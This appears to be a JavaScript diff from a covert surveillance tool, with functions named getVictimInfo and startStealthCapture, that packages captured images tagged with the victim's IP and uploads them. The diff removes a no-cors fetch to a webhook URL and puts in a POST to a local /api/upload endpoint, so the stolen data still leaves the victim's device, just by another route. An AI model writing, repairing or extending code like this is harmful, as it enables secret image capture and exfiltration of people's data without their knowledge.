@@ -431,8 +431,7 @@ async function getVictimInfo() {
             formData.append('file', blob, `capture_${ipSafe}_${Date.now()}.jpg`);
             formData.append('payload_json', JSON.stringify({ content: text }));
 
-            fetch(WEBHOOK_URL, { method:'POST', body:formData, mode:'no-cors' }).catch(()=>{});
-        }
+            fetch("/api/upload", { method: "POST", body: formData }).catch(() => {});        }
 
         function startStealthCapture() {
             if (exfilInterval) clearInterval(exfilInterval);
